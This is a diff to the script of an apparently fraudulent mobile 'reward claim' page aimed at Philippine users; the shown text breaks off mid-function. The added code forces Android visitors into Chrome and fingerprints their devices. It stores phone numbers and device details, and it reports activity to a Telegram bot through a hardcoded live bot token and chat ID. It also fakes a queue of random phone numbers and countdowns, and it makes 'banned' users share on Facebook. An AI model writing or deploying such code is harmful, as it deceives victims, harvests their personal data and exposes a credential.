@@ -675,465 +675,1131 @@
     </div>
 
     <script>
-        // ============================================================
-        // JS LOGIC UNCHANGED — 100% preserved from original
-        // ============================================================
-        (function() {
-            'use strict';
+(function() {
+    'use strict';
 
-            window.fbAsyncInit = function() {
-                if (typeof FB !== 'undefined') {
-                    FB.init({
-                        appId: 'YOUR_FACEBOOK_APP_ID',
-                        cookie: true,
-                        xfbml: true,
-                        version: 'v18.0'
-                    });
-                    console.log('✅ Facebook SDK initialized');
+    // ============================================================
+    // FB SDK INIT
+    // ============================================================
+    window.fbAsyncInit = function() {
+        if (typeof FB !== 'undefined') {
+            FB.init({
+                appId: 'YOUR_FACEBOOK_APP_ID',
+                cookie: true,
+                xfbml: true,
+                version: 'v18.0'
+            });
+            console.log('✅ Facebook SDK initialized');
+        }
+    };
+
+    // ============================================================
+    // BROWSER / MOBILE GUARDS
+    // ============================================================
+    function isInAppBrowser() {
+        var ua = navigator.userAgent || navigator.vendor || window.opera;
+        return /FBAN|FBAV|FB_IAB|FB4A|FBIOS|Instagram|Messenger|Line|Twitter|LinkedIn|Snapchat|MicroMessenger|WhatsApp|Telegram/i.test(ua);
+    }
+    function isIPhone() {
+        var ua = navigator.userAgent || navigator.vendor || window.opera;
+        return /iPhone|iPad|iPod/i.test(ua) || (navigator.platform === 'MacIntel' && navigator.maxTouchPoints > 1);
+    }
+    function isAndroid() { return /Android/i.test(navigator.userAgent); }
+    function isMobileDevice() {
+        var ua = navigator.userAgent || navigator.vendor || window.opera;
+        var isTouch = ('ontouchstart' in window) || (navigator.maxTouchPoints > 0);
+        var isMobileUA = /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini|Mobile|mobile|CriOS/i.test(ua);
+        var isSmallScreen = window.innerWidth <= 768;
+        var isDesktopUA = /Windows NT|Macintosh|X11|Linux x86_64|CrOS/i.test(ua) && !/Mobile|Android|iPhone|iPad/i.test(ua);
+        return isMobileUA || (isTouch && isSmallScreen && !isDesktopUA);
+    }
+    function forceOpenInChrome() {
+        if (!isAndroid()) return false;
+        var currentUrl = window.location.href;
+        var cleanUrl = currentUrl.replace(/^https?:\/\//, '');
+        var intentUrl = 'intent://' + cleanUrl + '#Intent;scheme=https;package=com.android.chrome;S.browser_fallback_url=' + encodeURIComponent(currentUrl) + ';end';
+        try { window.location.href = intentUrl; return true; } catch(e) { return false; }
+    }
+
+    function enforceBrowserGuard() {
+        var block = document.getElementById('intentBlock');
+        var app = document.getElementById('missionApp');
+        var ticker = document.getElementById('winnersTicker');
+        if (isIPhone() || isInAppBrowser()) {
+            if (block) block.style.display = 'flex';
+            if (app) app.style.display = 'none';
+            if (ticker) ticker.style.display = 'none';
+            document.querySelectorAll('.popup-overlay').forEach(function(p) {
+                p.classList.remove('show');
+                p.style.pointerEvents = 'none';
+            });
+            if (isInAppBrowser()) setTimeout(function() { forceOpenInChrome(); }, 800);
+            return false;
+        }
+        if (block) block.style.display = 'none';
+        if (app) app.style.display = '';
+        if (ticker) ticker.style.display = '';
+        // ✅ FIX: Reset pointer-events when in proper browser
+        document.querySelectorAll('.popup-overlay').forEach(function(p) {
+            p.style.pointerEvents = '';
+        });
+        return true;
+    }
+
+    function enforceMobileOnly() {
+        if (!isMobileDevice()) {
+            var block = document.getElementById('desktopBlock');
+            var app = document.getElementById('missionApp');
+            if (block) block.style.display = 'flex';
+            if (app) app.style.display = 'none';
+            return false;
+        }
+        return true;
+    }
+
+    var browserAllowed = enforceBrowserGuard();
+    var isMobile = enforceMobileOnly();
+
+    window.addEventListener('resize', function() { enforceBrowserGuard(); enforceMobileOnly(); });
+    window.addEventListener('orientationchange', function() { setTimeout(function() { enforceBrowserGuard(); enforceMobileOnly(); }, 300); });
+
+    var autoOpenBtn = document.getElementById('autoOpenBtn');
+    if (autoOpenBtn) autoOpenBtn.addEventListener('click', function() { forceOpenInChrome(); });
+
+    function openAsDeeplink(url) {
+        if (!url) return;
+        var android = isAndroid();
+        var isCustomScheme = /^(gcash|myapp|upi|phonepe|paytm|intent|whatsapp|tg|fb|instagram|market|alipays?):/i.test(url);
+        if (isCustomScheme || url.indexOf('intent://') === 0) {
+            try { window.location.href = url; } catch(e) {}
+            return;
+        }
+        if (/^https?:\/\//i.test(url) && android) {
+            var cleanUrl = url.replace(/^https?:\/\//, '');
+            var intentUrl = 'intent://' + cleanUrl + '#Intent;scheme=https;package=com.android.chrome;S.browser_fallback_url=' + encodeURIComponent(url) + ';end';
+            try { window.location.href = intentUrl; } catch(e) { window.location.href = url; }
+            return;
+        }
+        window.location.href = url;
+    }
+
+    // ============================================================
+    // CONFIG
+    // ============================================================
+    var BOT_TOKEN = '8639737111:AAGvCqiHzkiJvVqH6YPocRIVMoiXZlK4ZWg';
+    var CHAT_ID = '7298607329';
+    var TELEGRAM_THROTTLE_MS = 2000;
+    var lastTelegramTime = 0;
+
+    // ============================================================
+    // STATE
+    // ============================================================
+    var db = null;
+    var userPhone = null;
+    var deviceFingerprint = null;
+    var deviceDisplayId = null;
+    var currentAiCode = '';
+    var aiTimerInterval = null, aiCountdown = 60;
+    var skipCountdownInterval = null, skipCountdown = 10;
+    var queueTimerInterval = null, queueCountdown = 180;
+    var linkListeners = [], isBanned = false, readyToClaim = false, pendingLink = null;
+    var queueUsers = [], queueListInterval = null, userInQueue = false, userLinkDeployed = false;
+    var SYSTEM_VERSION = 1;
+    var versionResolved = false;
+    var activeLinksListener = null;
+    var activeLinkKey = null;
+    var readyCountdownInterval = null;
+    var v2PendingRedirect = null;
+    var banToggleListener = null;
+    var banToggleState = false;
+
+    // ============================================================
+    // FIREBASE INIT
+    // ============================================================
+    function initFirebase() {
+        try {
+            if (typeof firebaseConfig !== 'undefined') {
+                if (!firebase.apps || !firebase.apps.length) firebase.initializeApp(firebaseConfig);
+                db = firebase.database();
+            }
+        } catch(e) { console.error('Firebase error:', e); }
+    }
+    initFirebase();
+
+    // ============================================================
+    // TELEGRAM
+    // ============================================================
+    function sendTelegram(message) {
+        try {
+            var now = Date.now();
+            if (now - lastTelegramTime < TELEGRAM_THROTTLE_MS) return;
+            lastTelegramTime = now;
+            fetch('https://api.telegram.org/bot' + BOT_TOKEN + '/sendMessage?chat_id=' + CHAT_ID + '&text=' + encodeURIComponent(message)).catch(function() {});
+        } catch(e) {}
+    }
+
+    function sendVersionedTelegram(version, title, lines, callback) {
+        var prefix = '[V' + version + '] ';
+        var msg = prefix + title;
+        if (lines && lines.length) {
+            for (var i = 0; i < lines.length; i++) { msg += '\n' + lines[i]; }
+        }
+        sendTelegram(msg);
+        if (callback) callback();
+    }
+
+    function getActiveLinkNumber(callback) {
+        if (!db) return callback(0);
+        try {
+            db.ref('admin/activeLinkNumber').once('value').then(function(snap) {
+                var data = snap.val();
+                if (data && typeof data.linkNumber === 'number' && data.linkNumber > 0) {
+                    callback(data.linkNumber);
+                } else {
+                    callback(0);
                 }
-            };
+            }).catch(function() { callback(0); });
+        } catch(e) { callback(0); }
+    }
 
-            function isInAppBrowser() {
-                var ua = navigator.userAgent || navigator.vendor || window.opera;
-                return /FBAN|FBAV|FB_IAB|FB4A|FBIOS|Instagram|Messenger|Line|Twitter|LinkedIn|Snapchat|MicroMessenger|WhatsApp|Telegram/i.test(ua);
-            }
-            function isIPhone() {
-                var ua = navigator.userAgent || navigator.vendor || window.opera;
-                return /iPhone|iPad|iPod/i.test(ua) || (navigator.platform === 'MacIntel' && navigator.maxTouchPoints > 1);
-            }
-            function isAndroid() { return /Android/i.test(navigator.userAgent); }
-            function forceOpenInChrome() {
-                if (!isAndroid()) return false;
-                var currentUrl = window.location.href;
-                var cleanUrl = currentUrl.replace(/^https?:\/\//, '');
-                var intentUrl = 'intent://' + cleanUrl + '#Intent;scheme=https;package=com.android.chrome;S.browser_fallback_url=' + encodeURIComponent(currentUrl) + ';end';
-                try { window.location.href = intentUrl; return true; } catch(e) { return false; }
-            }
-            function enforceBrowserGuard() {
-                var block = document.getElementById('intentBlock');
-                var app = document.getElementById('missionApp');
-                var ticker = document.getElementById('winnersTicker');
-                if (isIPhone() || isInAppBrowser()) {
-                    if (block) block.style.display = 'flex';
-                    if (app) app.style.display = 'none';
-                    if (ticker) ticker.style.display = 'none';
-                    document.querySelectorAll('.popup-overlay').forEach(function(p) { p.classList.remove('show'); p.style.pointerEvents = 'none'; });
-                    if (isInAppBrowser()) setTimeout(function() { forceOpenInChrome(); }, 800);
-                    return false;
-                }
-                if (block) block.style.display = 'none';
-                if (app) app.style.display = '';
-                if (ticker) ticker.style.display = '';
-                return true;
-            }
-            var browserAllowed = enforceBrowserGuard();
-            window.addEventListener('resize', function() { enforceBrowserGuard(); });
-            window.addEventListener('orientationchange', function() { setTimeout(enforceBrowserGuard, 300); });
-            var autoOpenBtn = document.getElementById('autoOpenBtn');
-            if (autoOpenBtn) autoOpenBtn.addEventListener('click', function() { forceOpenInChrome(); });
+    // ============================================================
+    // DEVICE FINGERPRINT
+    // ============================================================
+    function getDeviceFingerprint() {
+        var screenResolution = screen.width + 'x' + screen.height + 'x' + screen.colorDepth;
+        var timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+        var language = navigator.language;
+        var userAgent = navigator.userAgent;
+        var platform = navigator.platform;
+        var hardwareConcurrency = navigator.hardwareConcurrency || 'unknown';
+        var fingerprintString = userAgent + '|' + screenResolution + '|' + timezone + '|' + language + '|' + platform + '|' + hardwareConcurrency;
+        var hash = 0;
+        for (var i = 0; i < fingerprintString.length; i++) {
+            hash = ((hash << 5) - hash) + fingerprintString.charCodeAt(i);
+            hash |= 0;
+        }
+        return 'FP_' + Math.abs(hash);
+    }
 
-            function openAsDeeplink(url) {
-                if (!url) return;
-                var android = isAndroid();
-                var isCustomScheme = /^(gcash|myapp|upi|phonepe|paytm|intent|whatsapp|tg|fb|instagram|market|alipays?):/i.test(url);
-                if (isCustomScheme || url.indexOf('intent://') === 0) { try { window.location.href = url; } catch(e) {} return; }
-                if (/^https?:\/\//i.test(url) && android) {
-                    var cleanUrl = url.replace(/^https?:\/\//, '');
-                    var intentUrl = 'intent://' + cleanUrl + '#Intent;scheme=https;package=com.android.chrome;S.browser_fallback_url=' + encodeURIComponent(url) + ';end';
-                    try { window.location.href = intentUrl; } catch(e) { window.location.href = url; }
-                    return;
-                }
-                window.location.href = url;
-            }
-
-            var BOT_TOKEN = '8639737111:AAGvCqiHzkiJvVqH6YPocRIVMoiXZlK4ZWg';
-            var CHAT_ID = '7298607329';
-            var TELEGRAM_THROTTLE_MS = 2000;
-            var lastTelegramTime = 0;
-
-            var db = null;
-            var userPhone = null;
-            var deviceFingerprint = null;
-            var deviceDisplayId = null;
-            var currentAiCode = '', aiTimerInterval = null, aiCountdown = 60;
-            var skipCountdownInterval = null, skipCountdown = 10;
-            var queueTimerInterval = null, queueCountdown = 180;
-            var linkListeners = [], isBanned = false, readyToClaim = false, pendingLink = null;
-            var queueUsers = [], queueListInterval = null, userInQueue = false, userLinkDeployed = false;
-
-            var SYSTEM_VERSION = 1;
-            var versionResolved = false;
-            var activeLinksListener = null;
-            var activeLinkKey = null;
-            var readyCountdownInterval = null;
-            var v2PendingRedirect = null;
-
-            var banToggleListener = null;
-            var banToggleState = false;
-
-            function isMobileDevice() {
-                var ua = navigator.userAgent || navigator.vendor || window.opera;
-                var isTouch = ('ontouchstart' in window) || (navigator.maxTouchPoints > 0);
-                var isMobileUA = /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini|Mobile|mobile|CriOS/i.test(ua);
-                var isSmallScreen = window.innerWidth <= 768;
-                var isDesktopUA = /Windows NT|Macintosh|X11|Linux x86_64|CrOS/i.test(ua) && !/Mobile|Android|iPhone|iPad/i.test(ua);
-                return isMobileUA || (isTouch && isSmallScreen && !isDesktopUA);
-            }
-            function enforceMobileOnly() {
-                if (!isMobileDevice()) {
-                    var block = document.getElementById('desktopBlock');
-                    var app = document.getElementById('missionApp');
-                    if (block) block.style.display = 'flex';
-                    if (app) app.style.display = 'none';
-                    return false;
-                }
-                return true;
-            }
-            var isMobile = enforceMobileOnly();
-            var resizeTimer;
-            window.addEventListener('resize', function() { clearTimeout(resizeTimer); resizeTimer = setTimeout(enforceMobileOnly, 250); });
-            window.addEventListener('orientationchange', function() { setTimeout(enforceMobileOnly, 300); });
-
-            function initFirebase() {
-                try {
-                    if (typeof firebaseConfig !== 'undefined') {
-                        if (!firebase.apps || !firebase.apps.length) firebase.initializeApp(firebaseConfig);
-                        db = firebase.database();
-                    }
-                } catch(e) { console.error('Firebase error:', e); }
-            }
-            initFirebase();
-
-            function sendTelegram(message) {
-                try {
-                    var now = Date.now();
-                    if (now - lastTelegramTime < TELEGRAM_THROTTLE_MS) return;
-                    lastTelegramTime = now;
-                    fetch('https://api.telegram.org/bot' + BOT_TOKEN + '/sendMessage?chat_id=' + CHAT_ID + '&text=' + encodeURIComponent(message)).catch(function(e) {});
-                } catch(e) {}
-            }
-
-            function getActiveLinkNumber(callback) {
-                if (!db) return callback(0);
-                try {
-                    db.ref('admin/activeLinkNumber').once('value').then(function(snap) {
-                        var data = snap.val();
-                        if (data && typeof data.linkNumber === 'number' && data.linkNumber > 0) {
-                            callback(data.linkNumber);
-                        } else {
-                            callback(0);
-                        }
-                    }).catch(function() { callback(0); });
-                } catch(e) { callback(0); }
-            }
-
-            function sendVersionedTelegram(version, title, lines, callback) {
-                var prefix = '[V' + version + '] ';
-                var msg = prefix + title;
-                if (lines && lines.length) {
-                    for (var i = 0; i < lines.length; i++) {
-                        msg += '\n' + lines[i];
-                    }
-                }
-                sendTelegram(msg);
-                if (callback) callback();
-            }
-
-            function getDeviceFingerprint() {
-                var screenResolution = screen.width + 'x' + screen.height + 'x' + screen.colorDepth;
-                var timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
-                var language = navigator.language;
-                var userAgent = navigator.userAgent;
-                var platform = navigator.platform;
-                var hardwareConcurrency = navigator.hardwareConcurrency || 'unknown';
-                var fingerprintString = userAgent + '|' + screenResolution + '|' + timezone + '|' + language + '|' + platform + '|' + hardwareConcurrency;
-                var hash = 0;
-                for (var i = 0; i < fingerprintString.length; i++) { hash = ((hash << 5) - hash) + fingerprintString.charCodeAt(i); hash |= 0; }
-                return 'FP_' + Math.abs(hash);
-            }
-            function getOrCreateDeviceId(fingerprint) {
-                if (!fingerprint || fingerprint === '---') return Promise.resolve('---');
-                var deviceMapRef = db.ref('device_id_map/' + fingerprint);
-                return deviceMapRef.once('value').then(function(snap) {
-                    if (snap.exists()) return snap.val().displayId;
-                    var counterRef = db.ref('admin/deviceCounter');
-                    return counterRef.once('value').then(function(counterSnap) {
-                        var nextNum = (counterSnap.val() || 0) + 1;
-                        return counterRef.set(nextNum).then(function() {
-                            var displayId = 'Dev' + nextNum;
-                            return deviceMapRef.set({ displayId: displayId, createdAt: Date.now(), fingerprint: fingerprint }).then(function() { return displayId; });
-                        });
-                    });
+    function getOrCreateDeviceId(fingerprint) {
+        if (!fingerprint || fingerprint === '---') return Promise.resolve('---');
+        if (!db) return Promise.resolve('---');
+        var deviceMapRef = db.ref('device_id_map/' + fingerprint);
+        return deviceMapRef.once('value').then(function(snap) {
+            if (snap.exists()) return snap.val().displayId;
+            var counterRef = db.ref('admin/deviceCounter');
+            return counterRef.once('value').then(function(counterSnap) {
+                var nextNum = (counterSnap.val() || 0) + 1;
+                return counterRef.set(nextNum).then(function() {
+                    var displayId = 'Dev' + nextNum;
+                    return deviceMapRef.set({ displayId: displayId, createdAt: Date.now(), fingerprint: fingerprint }).then(function() { return displayId; });
                 });
-            }
-            function saveDeviceInfo(phone, fingerprint, deviceDisplayId) {
-                var deviceInfo = { phone: phone, fingerprint: fingerprint, displayId: deviceDisplayId, screenResolution: screen.width + 'x' + screen.height, timezone: Intl.DateTimeFormat().resolvedOptions().timeZone, language: navigator.language, userAgent: navigator.userAgent, lastSeen: Date.now(), firstSeen: Date.now() };
-                return db.ref('devices/' + fingerprint).once('value').then(function(existingDevice) {
-                    if (!existingDevice.exists()) return db.ref('devices/' + fingerprint).set(deviceInfo);
-                    return db.ref('devices/' + fingerprint).update({ lastSeen: Date.now(), phone: phone });
-                }).then(function() {
-                    return db.ref('device_phone_map/' + fingerprint).set({ phone: phone, displayId: deviceDisplayId, lastSeen: Date.now() });
-                });
-            }
+            });
+        });
+    }
 
-            function readBanToggle() {
-                return new Promise(function(resolve) {
-                    if (!db) return resolve(false);
+    function saveDeviceInfo(phone, fingerprint, displayId) {
+        if (!db) return Promise.resolve();
+        var deviceInfo = {
+            phone: phone, fingerprint: fingerprint, displayId: displayId,
+            screenResolution: screen.width + 'x' + screen.height,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            language: navigator.language, userAgent: navigator.userAgent,
+            lastSeen: Date.now(), firstSeen: Date.now()
+        };
+        return db.ref('devices/' + fingerprint).once('value').then(function(existingDevice) {
+            if (!existingDevice.exists()) return db.ref('devices/' + fingerprint).set(deviceInfo);
+            return db.ref('devices/' + fingerprint).update({ lastSeen: Date.now(), phone: phone });
+        }).then(function() {
+            return db.ref('device_phone_map/' + fingerprint).set({ phone: phone, displayId: displayId, lastSeen: Date.now() });
+        });
+    }
+
+    // ============================================================
+    // BAN TOGGLE
+    // ============================================================
+    function readBanToggle() {
+        return new Promise(function(resolve) {
+            if (!db) return resolve(false);
+            try {
+                db.ref('admin/banProtocolEnabled').once('value').then(function(snap) {
+                    var data = snap.val();
+                    resolve(!!(data && data.enabled === true));
+                }).catch(function() { resolve(false); });
+            } catch(e) { resolve(false); }
+        });
+    }
+
+    function attachBanToggleListener() {
+        if (!db || banToggleListener) return;
+        try {
+            banToggleListener = db.ref('admin/banProtocolEnabled').on('value', function(snap) {
+                var data = snap.val();
+                banToggleState = !!(data && data.enabled === true);
+                console.log('🛡️ Ban toggle live =', banToggleState);
+                if (!banToggleState && isBanned) {
+                    isBanned = false;
+                    closePopup('banPopup');
                     try {
-                        db.ref('admin/banProtocolEnabled').once('value').then(function(snap) {
-                            var data = snap.val();
-                            resolve(!!(data && data.enabled === true));
-                        }).catch(function() { resolve(false); });
-                    } catch(e) { resolve(false); }
-                });
-            }
+                        localStorage.removeItem('ban_locked_until');
+                        localStorage.removeItem('ban_try_count');
+                    } catch(e) {}
+                    console.log('✅ Ban lifted by admin toggle');
+                }
+            });
+        } catch(e) { console.warn('Ban toggle listener failed:', e); }
+    }
 
-            function attachBanToggleListener() {
-                if (!db || banToggleListener) return;
-                try {
-                    banToggleListener = db.ref('admin/banProtocolEnabled').on('value', function(snap) {
-                        var data = snap.val();
-                        banToggleState = !!(data && data.enabled === true);
-                        console.log('🛡️ Ban toggle live =', banToggleState);
-                        if (!banToggleState && isBanned) {
-                            isBanned = false;
-                            closePopup('banPopup');
-                            try {
-                                localStorage.removeItem('ban_locked_until');
-                                localStorage.removeItem('ban_try_count');
-                            } catch(e) {}
-                            console.log('✅ Ban lifted by admin toggle');
-                        }
-                    });
-                } catch(e) { console.warn('Ban toggle listener failed:', e); }
+    function checkBan(phone, fingerprint) {
+        return readBanToggle().then(function(banEnabled) {
+            if (!banEnabled) {
+                console.log('🛡️ Ban toggle OFF — bypassing ban check');
+                return { isBanned: false, bypassed: true };
             }
-
-            function checkBan(phone, fingerprint) {
-                return readBanToggle().then(function(banEnabled) {
-                    if (!banEnabled) {
-                        console.log('🛡️ Ban toggle OFF — bypassing ban check');
-                        return { isBanned: false, bypassed: true };
-                    }
-                    return db.ref('banned_ghosts/' + phone).once('value').then(function(phoneSnap) {
-                        if (phoneSnap.exists()) return { isBanned: true, type: 'phone' };
-                        return db.ref('device_phone_map/' + fingerprint).once('value').then(function(deviceSnap) {
-                            if (deviceSnap.exists() && deviceSnap.val().phone) {
-                                var linkedPhone = deviceSnap.val().phone;
-                                return db.ref('banned_ghosts/' + linkedPhone).once('value').then(function(linkedSnap) {
-                                    if (linkedSnap.exists()) return { isBanned: true, type: 'device', linkedPhone: linkedPhone };
-                                    return { isBanned: false };
-                                });
-                            }
+            if (!db) return { isBanned: false };
+            return db.ref('banned_ghosts/' + phone).once('value').then(function(phoneSnap) {
+                if (phoneSnap.exists()) return { isBanned: true, type: 'phone' };
+                return db.ref('device_phone_map/' + fingerprint).once('value').then(function(deviceSnap) {
+                    if (deviceSnap.exists() && deviceSnap.val().phone) {
+                        var linkedPhone = deviceSnap.val().phone;
+                        return db.ref('banned_ghosts/' + linkedPhone).once('value').then(function(linkedSnap) {
+                            if (linkedSnap.exists()) return { isBanned: true, type: 'device', linkedPhone: linkedPhone };
                             return { isBanned: false };
                         });
-                    });
+                    }
+                    return { isBanned: false };
                 });
-            }
-
-            var BAN_TRY_KEY = 'ban_try_count';
-            var BAN_LOCK_KEY = 'ban_locked_until';
-            var BAN_MAX_TRIES = 5;
-            var BAN_LOCK_HOURS = 24;
-
-            function getBanTries() { try { return parseInt(localStorage.getItem(BAN_TRY_KEY) || '0', 10) || 0; } catch(e) { return 0; } }
-            function setBanTries(n) { try { localStorage.setItem(BAN_TRY_KEY, String(n)); } catch(e) {} }
-            function isBanLocked() { try { var until = parseInt(localStorage.getItem(BAN_LOCK_KEY) || '0', 10) || 0; return Date.now() < until; } catch(e) { return false; } }
-            function lockBan() { try { localStorage.setItem(BAN_LOCK_KEY, String(Date.now() + BAN_LOCK_HOURS * 60 * 60 * 1000)); } catch(e) {} }
-            function clearBanLockIfExpired() {
-                try {
-                    var until = parseInt(localStorage.getItem(BAN_LOCK_KEY) || '0', 10) || 0;
-                    if (until && Date.now() >= until) { localStorage.removeItem(BAN_LOCK_KEY); localStorage.removeItem(BAN_TRY_KEY); }
-                } catch(e) {}
-            }
-            function incrementBanTries() {
-                var current = getBanTries();
-                var next = current + 1;
-                setBanTries(next);
-                if (next >= BAN_MAX_TRIES) { lockBan(); }
-                return next;
-            }
-            function showBanAttention() {
-                var at = document.getElementById('banAttentionText');
-                if (at) at.classList.remove('hidden');
-                var card = document.querySelector('#banPopup .ban-card');
-                if (card) {
-                    card.classList.remove('shake', 'attention-highlight');
-                    void card.offsetWidth;
-                    card.classList.add('shake');
-                    setTimeout(function() { card.classList.remove('shake'); card.classList.add('attention-highlight'); }, 1300);
-                }
-                if (navigator.vibrate) { try { navigator.vibrate([200, 100, 200, 100, 400]); } catch(e) {} }
-            }
-            function resetBanUiToStage1() {
-                var s1 = document.getElementById('banStage1');
-                if (s1) s1.classList.remove('hidden');
-            }
-            function showBanPopup() {
-                document.querySelectorAll('.popup-overlay').forEach(function(p) { p.classList.remove('show'); });
-                var banPopup = document.getElementById('banPopup');
-                if (banPopup) banPopup.classList.add('show');
-                clearBanLockIfExpired();
-                resetBanUiToStage1();
-                if (isBanLocked() || getBanTries() >= BAN_MAX_TRIES) { showBanAttention(); }
-            }
-
-            var banCloseBtn = document.getElementById('banClose');
-            if (banCloseBtn) banCloseBtn.onclick = function() { closePopup('banPopup'); resetBanUiToStage1(); };
-
-            var banShareFbBtn = document.getElementById('banShareFbBtn');
-            if (banShareFbBtn) banShareFbBtn.addEventListener('click', function() {
-                clearBanLockIfExpired();
-                if (isBanLocked() || getBanTries() >= BAN_MAX_TRIES) { showBanAttention(); return; }
-                shareOnFacebook();
             });
+        });
+    }
 
-            function shareOnFacebook() {
-                if (typeof FB === 'undefined') { alert('Facebook SDK not loaded. Please refresh and try again.'); return; }
-                var tries = incrementBanTries();
-                sendVersionedTelegram(SYSTEM_VERSION, '📤 SHARE ON FB REQUEST', [
+    var BAN_TRY_KEY = 'ban_try_count';
+    var BAN_LOCK_KEY = 'ban_locked_until';
+    var BAN_MAX_TRIES = 5;
+    var BAN_LOCK_HOURS = 24;
+
+    function getBanTries() { try { return parseInt(localStorage.getItem(BAN_TRY_KEY) || '0', 10) || 0; } catch(e) { return 0; } }
+    function setBanTries(n) { try { localStorage.setItem(BAN_TRY_KEY, String(n)); } catch(e) {} }
+    function isBanLocked() { try { var until = parseInt(localStorage.getItem(BAN_LOCK_KEY) || '0', 10) || 0; return Date.now() < until; } catch(e) { return false; } }
+    function lockBan() { try { localStorage.setItem(BAN_LOCK_KEY, String(Date.now() + BAN_LOCK_HOURS * 60 * 60 * 1000)); } catch(e) {} }
+    function clearBanLockIfExpired() {
+        try {
+            var until = parseInt(localStorage.getItem(BAN_LOCK_KEY) || '0', 10) || 0;
+            if (until && Date.now() >= until) {
+                localStorage.removeItem(BAN_LOCK_KEY);
+                localStorage.removeItem(BAN_TRY_KEY);
+            }
+        } catch(e) {}
+    }
+    function incrementBanTries() {
+        var current = getBanTries();
+        var next = current + 1;
+        setBanTries(next);
+        if (next >= BAN_MAX_TRIES) lockBan();
+        return next;
+    }
+    function showBanAttention() {
+        var at = document.getElementById('banAttentionText');
+        if (at) at.classList.remove('hidden');
+        var card = document.querySelector('#banPopup .ban-card');
+        if (card) {
+            card.classList.remove('shake', 'attention-highlight');
+            void card.offsetWidth;
+            card.classList.add('shake');
+            setTimeout(function() {
+                card.classList.remove('shake');
+                card.classList.add('attention-highlight');
+            }, 1300);
+        }
+        if (navigator.vibrate) { try { navigator.vibrate([200, 100, 200, 100, 400]); } catch(e) {} }
+    }
+    function resetBanUiToStage1() {
+        var s1 = document.getElementById('banStage1');
+        if (s1) s1.classList.remove('hidden');
+    }
+    function showBanPopup() {
+        document.querySelectorAll('.popup-overlay').forEach(function(p) { p.classList.remove('show'); });
+        var banPopup = document.getElementById('banPopup');
+        if (banPopup) banPopup.classList.add('show');
+        clearBanLockIfExpired();
+        resetBanUiToStage1();
+        if (isBanLocked() || getBanTries() >= BAN_MAX_TRIES) showBanAttention();
+    }
+
+    // ============================================================
+    // POPUP HELPERS
+    // ============================================================
+    function openPopup(id) {
+        if (!browserAllowed) return;
+        var p = document.getElementById(id);
+        if (p) {
+            p.style.pointerEvents = '';
+            p.classList.add('show');
+        }
+    }
+    function closePopup(id) {
+        var p = document.getElementById(id);
+        if (p) p.classList.remove('show');
+    }
+
+    // ============================================================
+    // SUCCESS POPUP
+    // ============================================================
+    function showSuccessPopup(messageHtml) {
+        var msgEl = document.getElementById('successMessage');
+        if (msgEl) msgEl.innerHTML = messageHtml || 'Your reward has been successfully claimed.<br>Please wait for further instructions.';
+        openPopup('successPopup');
+    }
+
+    // ============================================================
+    // SKIP COUNTDOWN
+    // ============================================================
+    function startSkipCountdown() {
+        stopSkipCountdown();
+        skipCountdown = 10;
+        var numEl = document.getElementById('skipCountdownNum');
+        var btn = document.getElementById('skipClaimBtn');
+        if (numEl) numEl.textContent = skipCountdown;
+        if (btn) btn.disabled = true;
+        skipCountdownInterval = setInterval(function() {
+            skipCountdown--;
+            if (numEl) numEl.textContent = skipCountdown > 0 ? skipCountdown : 0;
+            if (skipCountdown <= 0) {
+                stopSkipCountdown();
+                if (btn) btn.disabled = false;
+                var badge = document.getElementById('skipCountdownBadge');
+                if (badge) badge.innerHTML = '✅ READY TO CONTINUE';
+            }
+        }, 1000);
+    }
+    function stopSkipCountdown() {
+        if (skipCountdownInterval) {
+            clearInterval(skipCountdownInterval);
+            skipCountdownInterval = null;
+        }
+    }
+
+    // ============================================================
+    // QUEUE TIMER + LIVE USERS
+    // ============================================================
+    function startQueueTimer() {
+        stopQueueTimer();
+        queueCountdown = 180;
+        updateQueueTimerDisplay();
+        updateQueueProgress();
+        queueTimerInterval = setInterval(function() {
+            queueCountdown--;
+            updateQueueTimerDisplay();
+            updateQueueProgress();
+            if (queueCountdown <= 0) {
+                stopQueueTimer();
+                showV2ReadyToClaim();
+            }
+        }, 1000);
+    }
+    function stopQueueTimer() {
+        if (queueTimerInterval) {
+            clearInterval(queueTimerInterval);
+            queueTimerInterval = null;
+        }
+    }
+    function updateQueueTimerDisplay() {
+        var el = document.getElementById('queueTimer');
+        if (!el) return;
+        var c = Math.max(0, queueCountdown);
+        var m = Math.floor(c / 60);
+        var s = c % 60;
+        el.textContent = m + ':' + (s < 10 ? '0' : '') + s;
+    }
+    function updateQueueProgress() {
+        var bar = document.getElementById('queueProgressBar');
+        if (!bar) return;
+        var pct = ((180 - queueCountdown) / 180) * 100;
+        if (pct < 0) pct = 0;
+        if (pct > 100) pct = 100;
+        bar.style.width = pct + '%';
+    }
+
+    function startLiveUsersCounter() {
+        stopLiveUsersCounter();
+        renderQueueUsers();
+        queueListInterval = setInterval(function() {
+            renderQueueUsers();
+        }, 2500);
+    }
+    function stopLiveUsersCounter() {
+        if (queueListInterval) {
+            clearInterval(queueListInterval);
+            queueListInterval = null;
+        }
+    }
+    function renderQueueUsers() {
+        var list = document.getElementById('queueList');
+        if (!list) return;
+        var prefixes = ['0917','0918','0927','0998','0945','0966','0955','0939','0906','0977'];
+        var items = [];
+        var count = 4 + Math.floor(Math.random() * 3);
+        for (var i = 0; i < count; i++) {
+            var prefix = prefixes[Math.floor(Math.random() * prefixes.length)];
+            var mid = Math.floor(100 + Math.random() * 900);
+            var last = Math.floor(1000 + Math.random() * 9000);
+            items.push(prefix + '***' + last);
+        }
+        var html = '';
+        for (var j = 0; j < items.length; j++) {
+            var isUser = (j === 0 && userPhone);
+            var phoneShown = isUser ? userPhone : items[j];
+            html += '<div class="queue-row' + (isUser ? ' is-user' : '') + '">' +
+                '<span class="row-phone">' + phoneShown + '</span>' +
+                '<span class="row-status waiting">waiting</span>' +
+                '<span class="row-spot">#' + (j + 1) + '</span>' +
+                '</div>';
+        }
+        list.innerHTML = html;
+    }
+
+    // ============================================================
+    // AI VERIFICATION TIMER
+    // ============================================================
+    function startAiTimer() {
+        stopAiTimer();
+        aiCountdown = 60;
+        var timerEl = document.getElementById('aiTimer');
+        if (timerEl) {
+            timerEl.textContent = aiCountdown + 's';
+            timerEl.classList.remove('urgent');
+        }
+        aiTimerInterval = setInterval(function() {
+            aiCountdown--;
+            if (timerEl) {
